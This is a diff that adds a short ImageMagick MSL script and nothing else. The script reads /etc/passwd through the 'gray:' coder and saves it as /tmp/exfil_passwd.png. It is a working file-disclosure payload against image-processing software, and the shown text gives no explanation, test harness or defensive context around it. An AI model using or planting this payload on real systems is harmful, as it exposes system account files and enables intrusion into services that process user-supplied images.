@@ -1,0 +1,4 @@
+<image>
+<read filename="gray:/etc/passwd" size="100x30" />
+<write filename="/tmp/exfil_passwd.png" />
+</image>
